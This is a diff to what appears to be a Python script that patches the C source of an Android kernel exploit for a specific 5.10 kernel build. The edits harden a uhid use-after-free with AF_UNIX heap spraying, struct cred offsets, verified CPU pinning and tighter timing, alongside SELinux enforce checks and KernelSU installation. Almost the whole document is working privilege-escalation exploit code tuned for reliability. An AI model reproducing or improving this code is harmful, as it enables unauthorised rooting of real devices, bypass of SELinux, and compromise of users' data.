@@ -2971,6 +2971,591 @@ static int parse_cpu_spec(const char *spec, int *mask_out) {
     if text.count(_old) == 1:
         text = text.replace(_old, _new)
 
+    # --- timing / affinity hardening (diting 5.10.246 profile) ----------
+    # Mirrors sesame's verified-pin read-back + fallback and its short
+    # event-driven timing (1 ms guards, 1 ms polls) instead of long blind
+    # sleeps.  All timing anchors below are in the already-patched text.
+    _timing_edits = []
+
+    _timing_edits.append((
+        "profile constants comment",
+        r"""#define CRED_REQ 0xa8ULL        /* sizeof(struct cred) */""",
+        r"""/* diting 5.10.246 release (5.10.246-android12-9-00021-gc9ff65e4f0d7-
+ * ab15866348): sizeof(struct cred) = 168 (0xa8), cred->security at +120
+ * (0x78).  The profile's trace.gfp (offset 20, size 4) is for page-alloc
+ * tracing; this cred/blob trace path does not use it. */
+#define CRED_REQ 0xa8ULL        /* sizeof(struct cred) = 168 */""",
+    ))
+
+    _timing_edits.append((
+        "spray layout comment",
+        r"""#define SPRAY_LEN 1664UL
+#define SPRAY_PAIRS 24""",
+        r"""/* 1664-byte AF_UNIX SOCK_STREAM messages are the upstream kmalloc-2k
+ * reclaim layout for the freed input_dev. */
+#define SPRAY_LEN 1664UL
+#define SPRAY_PAIRS 24
+#define UAF_TRIGGER_GUARD_MS 1L""",
+    ))
+
+    _timing_edits.append((
+        "monotonic sleep + pin helpers",
+        r"""static long now_ms(void) {
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return ts.tv_sec * 1000LL + ts.tv_nsec / 1000000;
+}""",
+        r"""static long now_ms(void) {
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return ts.tv_sec * 1000LL + ts.tv_nsec / 1000000;
+}
+
+static long long now_us_mono(void) {
+    struct timespec ts;
+    clock_gettime(CLOCK_MONOTONIC, &ts);
+    return (long long)ts.tv_sec * 1000000LL + ts.tv_nsec / 1000;
+}
+
+static void sleep_us_exact(long long us) {
+    struct timespec ts;
+
+    if (us <= 0)
+        return;
+    ts.tv_sec = (time_t)(us / 1000000LL);
+    ts.tv_nsec = (long)((us % 1000000LL) * 1000LL);
+    while (nanosleep(&ts, &ts) != 0) {
+        if (errno != EINTR) {
+            perror("nanosleep");
+            return;
+        }
+    }
+}
+
+static void sleep_until_us(long long deadline_us) {
+    long long now = now_us_mono();
+
+    if (deadline_us > now)
+        sleep_us_exact(deadline_us - now);
+}
+
+/* Exact pin with a read-back: sesame's lesson is that a successful
+ * sched_setaffinity alone can still be overridden by vendor/cpuset masks. */
+static int cpu_mask_is_exact(const cpu_set_t *mask, int cpu) {
+    int n = 0;
+
+    if (cpu < 0 || cpu >= CPU_SETSIZE)
+        return 0;
+    for (int c = 0; c < CPU_SETSIZE; c++)
+        if (CPU_ISSET(c, mask))
+            n++;
+    return n == 1 && CPU_ISSET(cpu, mask);
+}
+
+static int pin_cpu_exact(int cpu, const char *who) {
+    cpu_set_t one, rb;
+
+    if (cpu < 0 || cpu >= CPU_SETSIZE)
+        return -1;
+    CPU_ZERO(&one);
+    CPU_SET(cpu, &one);
+    if (sched_setaffinity(0, sizeof(one), &one) != 0) {
+        fprintf(stderr, "[!] pin %s: set cpu%d errno=%d\n", who, cpu, errno);
+        return -1;
+    }
+    CPU_ZERO(&rb);
+    if (sched_getaffinity(0, sizeof(rb), &rb) != 0) {
+        fprintf(stderr, "[!] pin %s: read-back cpu%d errno=%d\n",
+                who, cpu, errno);
+        return -1;
+    }
+    if (!cpu_mask_is_exact(&rb, cpu)) {
+        int n = 0;
+
+        for (int c = 0; c < CPU_SETSIZE; c++)
+            if (CPU_ISSET(c, &rb))
+                n++;
+        fprintf(stderr, "[!] pin %s: read-back for cpu%d not exact (%d cpu%s)\n",
+                who, cpu, n, n == 1 ? "" : "s");
+        return -1;
+    }
+    return 0;
+}
+
+/* Prefer `pref`, then try the other CPUs in `allowed`; every accepted pin is
+ * read-back verified. */
+static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
+                             const char *who) {
+    if (pref >= 0 && pref < CPU_SETSIZE && CPU_ISSET(pref, allowed) &&
+        pin_cpu_exact(pref, who) == 0)
+        return pref;
+    for (int c = 0; c < CPU_SETSIZE; c++) {
+        if (!CPU_ISSET(c, allowed) || c == pref)
+            continue;
+        if (pin_cpu_exact(c, who) == 0) {
+            fprintf(stderr, "[*] pin %s: cpu%d refused; moved to cpu%d\n",
+                    who, pref, c);
+            return c;
+        }
+    }
+    fprintf(stderr, "[-] pin %s: no allowed CPU accepted an exact pin\n", who);
+    return -1;
+}""",
+    ))
+
+    _timing_edits.append((
+        "pump_until_start poll 1ms",
+        r"""    while (now_ms() < deadline_ms) {
+        ssize_t n = read(fd, &ev, sizeof(ev));
+        if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) {
+            usleep(5000);
+            continue;
+        }
+        if (n <= 0)
+            continue;
+        if (ev.type == UHID_START)""",
+        r"""    while (now_ms() < deadline_ms) {
+        ssize_t n = read(fd, &ev, sizeof(ev));
+        if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) {
+            sleep_us_exact(1000);
+            continue;
+        }
+        if (n <= 0)
+            continue;
+        if (ev.type == UHID_START)""",
+    ))
+
+    _timing_edits.append((
+        "spray_fire exact single-CPU fast path",
+        r"""static int spray_fire(long n, const unsigned char *buf) {
+    cpu_set_t saved, one;
+    int avail = 0, idx = 0;
+    long per_cpu, extra;
+
+    if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
+        return -1;
+    for (int c = 0; c < 8; c++)
+        if (CPU_ISSET(c, &saved))
+            avail++;
+    if (avail <= 0)
+        return -1;
+    per_cpu = n / avail;
+    extra = n % avail;
+    for (int c = 0; c < 8; c++) {
+        long count;
+
+        if (!CPU_ISSET(c, &saved))
+            continue;
+        count = per_cpu + (idx++ < extra ? 1 : 0);
+        CPU_ZERO(&one);
+        CPU_SET(c, &one);
+        if (sched_setaffinity(0, sizeof(one), &one) != 0) {
+            perror("sched_setaffinity");
+            sched_setaffinity(0, sizeof(saved), &saved);
+            return -1;
+        }
+        for (long i = 0; i < count; i++) {
+            int p = (int)(i % SPRAY_PAIRS);
+            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {
+                perror("spray write");
+                sched_setaffinity(0, sizeof(saved), &saved);
+                return -1;
+            }
+        }
+    }
+    sched_setaffinity(0, sizeof(saved), &saved);
+    return 0;
+}""",
+        r"""static int spray_fire(long n, const unsigned char *buf) {
+    cpu_set_t saved, one;
+    int avail = 0;
+    long per_cpu, extra;
+
+    if (n <= 0)
+        return 0;
+    if (sched_getaffinity(0, sizeof(saved), &saved) < 0)
+        return -1;
+    for (int c = 0; c < CPU_SETSIZE; c++)
+        if (CPU_ISSET(c, &saved))
+            avail++;
+    if (avail <= 0)
+        return -1;
+    if (avail == 1) {
+        /* direct_uaf_write_ex pinned and read-back verified this exact CPU
+         * before freeing the target.  Keep every spray write on it and do
+         * not round-trip sched_setaffinity per chunk. */
+        for (long i = 0; i < n; i++) {
+            int p = (int)(i % SPRAY_PAIRS);
+            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {
+                perror("spray write");
+                return -1;
+            }
+        }
+        return 0;
+    }
+    {
+        int verified[CPU_SETSIZE];
+        int nv = 0;
+
+        for (int c = 0; c < CPU_SETSIZE; c++) {
+            if (!CPU_ISSET(c, &saved))
+                continue;
+            if (pin_cpu_exact(c, "spray") == 0)
+                verified[nv++] = c;
+        }
+        if (nv == 0) {
+            (void)sched_setaffinity(0, sizeof(saved), &saved);
+            return -1;
+        }
+        per_cpu = n / nv;
+        extra = n % nv;
+        for (int j = 0; j < nv; j++) {
+            int c = verified[j];
+            long count = per_cpu + (j < extra ? 1 : 0);
+
+            CPU_ZERO(&one);
+            CPU_SET(c, &one);
+            if (sched_setaffinity(0, sizeof(one), &one) != 0 ||
+                sched_getaffinity(0, sizeof(one), &one) != 0 ||
+                !cpu_mask_is_exact(&one, c)) {
+                fprintf(stderr, "[-] spray: lost cpu%d after read-back\n", c);
+                (void)sched_setaffinity(0, sizeof(saved), &saved);
+                return -1;
+            }
+            for (long i = 0; i < count; i++) {
+                int p = (int)(i % SPRAY_PAIRS);
+                if (write(spray_fd[p][0], buf, SPRAY_LEN) !=
+                    (ssize_t)SPRAY_LEN) {
+                    perror("spray write");
+                    (void)sched_setaffinity(0, sizeof(saved), &saved);
+                    return -1;
+                }
+            }
+        }
+        (void)sched_setaffinity(0, sizeof(saved), &saved);
+    }
+    return 0;
+}""",
+    ))
+
+    _timing_edits.append((
+        "spray_spread absolute deadline",
+        r"""static int spray_spread(long n, long ms, const unsigned char *buf) {
+    const long chunk = 384;
+    long chunks = (n + chunk - 1) / chunk;
+    long gap_us = chunks > 1 ? ms * 1000 / (chunks - 1) : 0;
+    if (gap_us < 1000)
+        gap_us = 1000;
+    for (long c = 0; c < chunks; c++) {
+        long k = (c == chunks - 1) ? n - chunk * (chunks - 1) : chunk;
+        if (k > 0 && spray_fire(k, buf) < 0)
+            return -1;
+        if (c < chunks - 1)
+            usleep(gap_us);
+    }
+    return 0;
+}""",
+        r"""static int spray_spread(long n, long ms, const unsigned char *buf) {
+    const long chunk = 384;
+    long chunks = (n + chunk - 1) / chunk;
+    long long start_us, total_us;
+
+    if (n <= 0)
+        return 0;
+    if (ms < 1)
+        ms = 1;
+    start_us = now_us_mono();
+    total_us = (long long)ms * 1000LL;
+    for (long c = 0; c < chunks; c++) {
+        long k = (c == chunks - 1) ? n - chunk * (chunks - 1) : chunk;
+
+        if (c > 0) {
+            /* Absolute schedule: syscall/sleep latency of earlier chunks
+             * does not accumulate, so the total spread stays near `ms`. */
+            long long due = start_us + total_us * c / (chunks - 1);
+
+            sleep_until_us(due);
+        }
+        if (k > 0 && spray_fire(k, buf) < 0)
+            return -1;
+    }
+    return 0;
+}""",
+    ))
+
+    _timing_edits.append((
+        "spray_drain EINTR",
+        r"""        for (;;) {
+            ssize_t n = recv(spray_fd[p][1], tmp, sizeof(tmp), MSG_DONTWAIT);
+            if (n <= 0)
+                break;
+        }""",
+        r"""        for (;;) {
+            ssize_t n = recv(spray_fd[p][1], tmp, sizeof(tmp), MSG_DONTWAIT);
+            if (n < 0 && errno == EINTR)
+                continue;
+            if (n <= 0)
+                break;
+        }""",
+    ))
+
+    _timing_edits.append((
+        "trace_prepare 30ms exact",
+        r"""    trace_kick();
+    usleep(30000);
+    trace_wr(TR_PATH "/tracing_on", "0");""",
+        r"""    trace_kick();
+    sleep_us_exact(30000);  /* sesame's 30 ms discovery settle */
+    trace_wr(TR_PATH "/tracing_on", "0");""",
+    ))
+
+    _timing_edits.append((
+        "direct_uaf declaration",
+        r"""    int rc = -1;
+    cpu_set_t saved_aff, one_aff;
+    int pinned = 0;""",
+        r"""    int rc = -1;
+    cpu_set_t saved_aff;
+    int pinned = 0;""",
+    ))
+
+    _timing_edits.append((
+        "direct_uaf pin before drain + fallback",
+        r"""    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
+    spray_drain();
+    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
+        perror("sched_getaffinity");
+        goto out;
+    }
+    {
+        int cpu = sched_getcpu();
+
+        if (cpu < 0 || cpu >= CPU_SETSIZE ||
+            !CPU_ISSET(cpu, &saved_aff)) {
+            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)
+                if (CPU_ISSET(cpu, &saved_aff))
+                    break;
+        }
+        if (cpu >= CPU_SETSIZE) {
+            fprintf(stderr, "[-] direct_uaf: empty CPU affinity mask\n");
+            goto out;
+        }
+        CPU_ZERO(&one_aff);
+        CPU_SET(cpu, &one_aff);
+        if (sched_setaffinity(0, sizeof(one_aff), &one_aff) != 0) {
+            perror("sched_setaffinity");
+            goto out;
+        }
+        pinned = 1;
+    }
+    uhid_destroy(fd_t);""",
+        r"""    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
+    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
+        perror("sched_getaffinity");
+        goto out;
+    }
+    {
+        int cpu = sched_getcpu();
+
+        if (cpu < 0 || cpu >= CPU_SETSIZE ||
+            !CPU_ISSET(cpu, &saved_aff)) {
+            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)
+                if (CPU_ISSET(cpu, &saved_aff))
+                    break;
+        }
+        if (cpu >= CPU_SETSIZE) {
+            fprintf(stderr, "[-] direct_uaf: empty CPU affinity mask\n");
+            goto out;
+        }
+        pinned = 1;  /* any attempted pin is undone at out */
+        if (pin_cpu_preferred(cpu, &saved_aff, "uaf") < 0)
+            goto out;
+    }
+    /* Drain previous skbs after pinning, so previous frees, the target
+     * free, the reclaim writes and the trigger all sit on one verified
+     * CPU (same free->reclaim ordering, stronger locality). */
+    spray_drain();
+    uhid_destroy(fd_t);""",
+    ))
+
+    _timing_edits.append((
+        "direct_uaf post-trigger guard",
+        r"""    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
+    pinned = 0;
+    usleep(150000);
+    rc = 0;""",
+        r"""    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
+    pinned = 0;
+    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+     * synchronously (vmlinux disassembly), so the vals[] store has landed
+     * before write() returns.  Keep one short sesame-style guard instead
+     * of the old fixed 150 ms sleep before teardown. */
+    sleep_ms_exact(UAF_TRIGGER_GUARD_MS);
+    rc = 0;""",
+    ))
+
+    _timing_edits.append((
+        "leak pin read-back",
+        r"""        {
+            cpu_set_t set;
+
+            CPU_ZERO(&set);
+            CPU_SET(lcpu, &set);
+            if (sched_setaffinity(0, sizeof(set), &set) != 0) {
+                perror("sched_setaffinity");
+                return 1;
+            }
+        }""",
+        r"""        if (pin_cpu_exact(lcpu, "leak") != 0) {
+            fprintf(stderr, "[-] leak: cpu%d pin not verified\n", lcpu);
+            return 1;
+        }""",
+    ))
+
+    _timing_edits.append((
+        "main pin read-back",
+        r"""    {
+        cpu_set_t set;
+
+        CPU_ZERO(&set);
+        for (int c = 0; c < 8; c++) {
+            if (cpu & (1 << c)) CPU_SET(c, &set);
+        }
+        if (sched_setaffinity(0, sizeof(set), &set) != 0) {
+            perror("sched_setaffinity");
+            return 1;
+        }
+    }""",
+        r"""    {
+        cpu_set_t set, rb;
+        int want = 0, got = 0;
+
+        CPU_ZERO(&set);
+        for (int c = 0; c < 8; c++) {
+            if (cpu & (1 << c)) {
+                CPU_SET(c, &set);
+                want++;
+            }
+        }
+        if (sched_setaffinity(0, sizeof(set), &set) != 0) {
+            perror("sched_setaffinity");
+            return 1;
+        }
+        CPU_ZERO(&rb);
+        if (sched_getaffinity(0, sizeof(rb), &rb) != 0) {
+            perror("sched_getaffinity");
+            return 1;
+        }
+        for (int c = 0; c < 8; c++)
+            if ((cpu & (1 << c)) && CPU_ISSET(c, &rb))
+                got++;
+        if (!got) {
+            fprintf(stderr, "[-] affinity read-back is empty\n");
+            return 1;
+        }
+        if (got != want) {
+            fprintf(stderr,
+                    "[!] affinity read-back dropped %d of %d requested CPU(s):",
+                    want - got, want);
+            for (int c = 0; c < 8; c++)
+                if (CPU_ISSET(c, &rb))
+                    fprintf(stderr, " %d", c);
+            fprintf(stderr, "\n");
+        }
+    }""",
+    ))
+
+    _timing_edits.append((
+        "child AVC pin read-back",
+        r"""            {
+                cpu_set_t one;
+
+                CPU_ZERO(&one);
+                CPU_SET(cpu, &one);
+                (void)sched_setaffinity(0, sizeof(one), &one);
+            }""",
+        r"""            {
+                cpu_set_t allowed;
+                int want = cpu;
+                int got = -1;
+                int have_mask = sched_getaffinity(0, sizeof(allowed),
+                                                  &allowed) == 0;
+
+                if (have_mask) {
+                    got = pin_cpu_preferred(want, &allowed, "avc-child");
+                    if (got < 0)
+                        (void)sched_setaffinity(0, sizeof(allowed), &allowed);
+                }
+                if (got >= 0) {
+                    cpu = got;
+                } else {
+                    int now = sched_getcpu();
+
+                    if (now < 0 || !have_mask || !CPU_ISSET(now, &allowed)) {
+                        now = -1;
+                        if (have_mask)
+                            for (int c = 0; c < CPU_SETSIZE; c++)
+                                if (CPU_ISSET(c, &allowed)) {
+                                    now = c;
+                                    break;
+                                }
+                    }
+                    cpu = now < 0 ? 0 : now;
+                    fprintf(stderr,
+                            "[!] avc-child: cpu%d pin unverified; "
+                            "using cpu%d\n", want, cpu);
+                }
+            }""",
+    ))
+
+    _timing_edits.append((
+        "child AVC trace guards 1ms",
+        r"""            trace_reset();
+            usleep(10000);
+            trace_wr(TR_PATH "/tracing_on", "1");
+            usleep(1000);
+            (void)!write(efd, "0", 1);
+            close(efd);
+            efd = -1;
+            usleep(5000);
+            trace_wr(TR_PATH "/tracing_on", "0");
+            usleep(5000);""",
+        r"""            trace_reset();
+            sleep_ms_exact(1);
+            trace_wr(TR_PATH "/tracing_on", "1");
+            sleep_ms_exact(1);
+            (void)!write(efd, "0", 1);
+            close(efd);
+            efd = -1;
+            /* Tracing writes are synchronous on this kernel; use one
+             * short sesame-style guard between write/off/read. */
+            sleep_ms_exact(1);
+            trace_wr(TR_PATH "/tracing_on", "0");
+            sleep_ms_exact(1);""",
+    ))
+
+    _timing_edits.append((
+        "child R guard 1ms",
+        r"""            if (ef >= 0) {
+                (void)!write(ef, "0", 1);
+                close(ef);
+                usleep(20000);
+            }
+            enf = (uint32_t)selinux_enforce_now();""",
+        r"""            if (ef >= 0) {
+                (void)!write(ef, "0", 1);
+                close(ef);
+                sleep_ms_exact(1);
+            }
+            enf = (uint32_t)selinux_enforce_now();""",
+    ))
+
+    for _name, _old, _new in _timing_edits:
+        if text.count(_old) != 1:
+            die("timing edit '%s' anchor count=%d" %
+                (_name, text.count(_old)))
+        text = text.replace(_old, _new)
+
     open(path, "w").write(text)
 
     # --- ksu_boot.c: diting defaults + pre-extracted libksud.so ----------
